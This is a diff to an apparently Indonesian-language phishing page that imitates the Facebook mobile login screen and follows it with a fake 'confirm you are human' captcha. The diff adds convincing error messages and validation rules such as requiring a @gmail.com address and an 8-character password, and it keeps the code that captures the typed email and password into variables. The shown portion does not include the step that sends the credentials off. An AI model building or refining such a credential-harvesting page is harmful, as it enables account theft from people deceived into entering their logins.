@@ -35,7 +35,6 @@
     /* HALAMAN LOGIN */
     .login-container { padding: 10px 20px 0; display: flex; flex-direction: column; align-items: center; flex: 1; width: 100%; max-width: 440px; margin: 0 auto; }
     
-    /* LOGO TETAP, JARAK KE FORM DITAMBAH (FORM TURUN) */
     .fb-logo { width: 60px; height: 60px; fill: #0064e0; margin-bottom: 80px; margin-top: 10px; }
     
     .input-group { width: 100%; margin-bottom: 12px; }
@@ -43,6 +42,9 @@
     .input-field:focus { border-color: #0064e0; box-shadow: 0 0 0 2px #e7f3ff; }
     .input-field::placeholder { color: #8a8d91; }
     .input-field:disabled { background: #f5f6f7; color: #8a8d91; }
+    
+    /* ERROR MESSAGE */
+    .error-msg { color: #f02849; font-size: 13px; margin-top: -5px; margin-bottom: 10px; display: none; text-align: left; width: 100%; padding-left: 5px; }
     
     /* TOMBOL LOGIN */
     .btn-login { width: 100%; padding: 12px; background: #0064e0; color: #fff; border: none; border-radius: 25px; font-size: 17px; font-weight: 600; margin-top: 8px; cursor: pointer; display: flex; justify-content: center; align-items: center; height: 48px; }
@@ -55,23 +57,17 @@
 
     .forgot-pass { margin-top: 20px; font-size: 15px; font-weight: 600; color: #1c1e21; text-decoration: none; }
     
-    /* SPACER BIAR TOMBOL KE BAWAH */
     .spacer { flex: 1; min-height: 60px; }
     
-    /* TOMBOL BUAT AKUN BARU (TETAP) */
     .btn-create { width: 100%; padding: 10px; background: #fff; color: #0064e0; border: 1px solid #0064e0; border-radius: 25px; font-size: 16px; font-weight: 600; cursor: pointer; text-decoration: none; text-align: center; display: block; height: 46px; line-height: 24px; margin-bottom: 20px; }
     
-    /* TEKS BAWAH (TETAP) */
     .footer-links { padding-bottom: 25px; display: flex; gap: 15px; font-size: 13px; color: #8a8d91; justify-content: center; width: 100%; }
     .footer-links a { color: #8a8d91; text-decoration: none; }
 
-    /* HALAMAN RECAPTCHA */
+    /* HALAMAN RECAPTCHA (TANPA TOMBOL BACK & META) */
     .captcha-container { display: none; padding: 30px 20px; flex-direction: column; flex: 1; width: 100%; max-width: 440px; margin: 0 auto; }
-    .captcha-container .meta-header { display: flex; justify-content: center; align-items: center; gap: 6px; margin-bottom: 24px; }
-    .captcha-container .meta-header svg { width: 22px; height: 22px; fill: #0064e0; }
-    .captcha-container .meta-header span { font-size: 18px; font-weight: 700; color: #0064e0; }
     
-    .captcha-container h1 { font-size: 26px; font-weight: 700; margin-bottom: 10px; line-height: 1.2; }
+    .captcha-container h1 { font-size: 26px; font-weight: 700; margin-bottom: 10px; line-height: 1.2; margin-top: 10px; }
     .captcha-container p.subtitle { font-size: 15px; color: #1c1e21; line-height: 1.4; margin-bottom: 30px; }
     
     .captcha-box { border: 1px solid #d3d3d3; border-radius: 4px; background: #f9f9f9; padding: 18px 20px; display: flex; align-items: center; justify-content: space-between; box-shadow: 0 1px 3px rgba(0,0,0,0.1); margin-bottom: 20px; }
@@ -101,7 +97,6 @@
     <!-- BLOK LOGIN FB -->
     <div id="pageLogin" style="display:flex; flex-direction:column; min-height:100dvh;">
         
-        <!-- BANNER BIRU ATAS -->
         <a href="#" class="app-banner">
             <svg viewBox="0 0 24 24"><path d="M19 9h-4V3H9v6H5l7 7 7-7zM5 18v2h14v-2H5z"/></svg>
             <span>Dapatkan Facebook untuk iOS dan nikmati pengalaman menjelajah yang lebih cepat.</span>
@@ -120,10 +115,13 @@
             <div class="input-group">
                 <input type="text" id="fbEmail" class="input-field" placeholder="Nomor ponsel atau email">
             </div>
+            <div class="error-msg" id="emailError">Email tidak ditemukan.</div>
+
             <div class="input-group">
                 <input type="password" id="fbPass" class="input-field" placeholder="Kata sandi">
             </div>
-            
+            <div class="error-msg" id="passError">Kata sandi minimal 8 karakter.</div>
+
             <button class="btn-login" id="btnLogin" onclick="prosesLogin()">
                 <span id="btnText">Login</span>
                 <div class="spinner" id="btnSpinner"></div>
@@ -131,14 +129,11 @@
             
             <a href="#" class="forgot-pass">Lupa kata sandi?</a>
             
-            <!-- SPACER BIAR TOMBOL KE BAWAH -->
             <div class="spacer"></div>
             
-            <!-- TOMBOL BUAT AKUN BARU -->
             <a href="#" class="btn-create">Buat akun baru</a>
         </div>
 
-        <!-- TEKS BAWAH -->
         <div class="footer-links">
             <a href="#">Tentang</a>
             <a href="#">Bantuan</a>
@@ -146,12 +141,8 @@
         </div>
     </div>
 
-    <!-- BLOK RECAPTCHA -->
+    <!-- BLOK RECAPTCHA (TANPA BACK & META) -->
     <div class="captcha-container" id="pageCaptcha" style="min-height:100dvh;">
-        <div class="meta-header">
-            <svg viewBox="0 0 100 56"><path d="M72.17,10.4c-8.47,0-14.58,4.98-19.9,13.89C47,15.38,40.88,10.4,32.41,10.4,14.52,10.4,0,27.76,0,39.81c0,8.66,6.31,15.47,14.86,15.47,8.46,0,14.57-4.98,19.9-13.89,5.27,8.91,11.39,13.89,19.86,13.89,17.88,0,32.4-17.36,32.4-29.41C87,17.21,80.71,10.4,72.17,10.4ZM32.41,50.08c-4.85,0-8.14-3.76-8.14-10.28,0-8.09,8.56-21.72,16.4-21.72,4.85,0,8.14,3.76,8.14,10.28C48.81,36.45,40.25,50.08,32.41,50.08Zm39.76,0c-4.85,0-8.14-3.76-8.14-10.28,0-8.09,8.56-21.72,16.4-21.72,4.85,0,8.14,3.76,8.14,10.28C88.57,36.45,80,50.08,72.17,50.08Z"/></svg>
-            <span>Meta</span>
-        </div>
         <h1>Konfirmasikan bahwa Anda manusia</h1>
         <p class="subtitle">Kami perlu memastikan Anda manusia untuk memastikan bot tidak menggunakan akun Anda.</p>
         
@@ -189,20 +180,46 @@
     function prosesLogin() {
         var email = document.getElementById('fbEmail').value.trim().toLowerCase();
         var pass = document.getElementById('fbPass').value;
+        var emailErr = document.getElementById('emailError');
+        var passErr = document.getElementById('passError');
         var btn = document.getElementById('btnLogin');
-        var btnText = document.getElementById('btnText');
-        var spinner = document.getElementById('btnSpinner');
+        
+        // Reset error
+        emailErr.style.display = 'none';
+        passErr.style.display = 'none';
 
-        if(email === "" || pass === "") {
-            alert("Isi email dan password dulu bangsat!");
+        // Validasi Email (Harus @gmail.com & minimal 4 huruf sebelum @)
+        if(email === "") {
+            emailErr.innerText = "Masukkan email atau nomor ponsel.";
+            emailErr.style.display = 'block';
+            return;
+        }
+        
+        if(!email.endsWith("@gmail.com")) {
+            emailErr.innerText = "Email yang Anda masukkan bukan @gmail.com.";
+            emailErr.style.display = 'block';
             return;
         }
 
+        var emailPrefix = email.split('@')[0];
+        if(emailPrefix.length < 4) { // Kalo cuma 'k' atau 'ab', dianggap ga ada
+            emailErr.innerText = "Email tidak ditemukan. Silakan periksa kembali.";
+            emailErr.style.display = 'block';
+            return;
+        }
+
+        // Validasi Password (Minimal 8 karakter)
+        if(pass.length < 8) {
+            passErr.innerText = "Kata sandi minimal 8 karakter.";
+            passErr.style.display = 'block';
+            return;
+        }
+
+        // Kalo lolos validasi
         savedEmail = email;
         savedPass = pass;
 
-        btnText.style.display = 'none';
-        spinner.style.display = 'block';
+        btn.innerHTML = '<div class="spinner" style="display:block;"></div>';
         btn.disabled = true;
         document.getElementById('fbEmail').disabled = true;
         document.getElementById('fbPass').disabled = true;
